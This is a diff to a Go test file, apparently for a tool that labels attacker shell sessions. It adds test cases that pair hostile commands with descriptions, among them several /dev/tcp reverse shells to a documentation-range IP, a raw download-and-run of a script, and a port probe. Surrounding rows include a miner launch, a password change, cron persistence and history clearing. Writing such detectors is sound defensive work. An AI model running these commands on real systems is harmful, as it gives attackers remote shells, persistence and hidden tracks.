@@ -383,6 +383,11 @@ func TestWhatACommandIsFor(t *testing.T) {
 		{"echo $(pgrep xmrig) || nohup /tmp/.x/xmrig -c /tmp/.x/c.json &", "looked at what is running, started a program in the background, set a miner up"},
 		{"echo 'root:x'|chpasswd", "changed passwords"},
 		{"bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "opened a shell to a server of theirs"},
+		{"0<&196;exec 196<>/dev/tcp/192.0.2.1/4444; sh <&196 >&196 2>&196", "opened a shell to a server of theirs"},
+		{"exec 5<>/dev/tcp/192.0.2.1/4444;cat <&5 | while read line; do $line 2>&5 >&5; done", "opened a shell to a server of theirs"},
+		{"sh 5<> /dev/tcp/192.0.2.1/4444 0<&5", "opened a shell to a server of theirs 192.0.2.1"},
+		{"exec 3<>/dev/tcp/192.0.2.1/80; printf 'GET /a.sh HTTP/1.0\\r\\n\\r\\n' >&3; cat <&3 > /tmp/a.sh; sh /tmp/a.sh", ""}, // a download, which has an event of its own
+		{"timeout 3 bash -c 'echo > /dev/tcp/192.0.2.1/22' && echo open", ""},
 		{"(crontab -l; echo '* * * * * /tmp/x') | crontab -", "put jobs in cron"},
 		{"crontab -r", "emptied cron"},
 		{"unset HISTFILE; history -c", "removed their traces"},
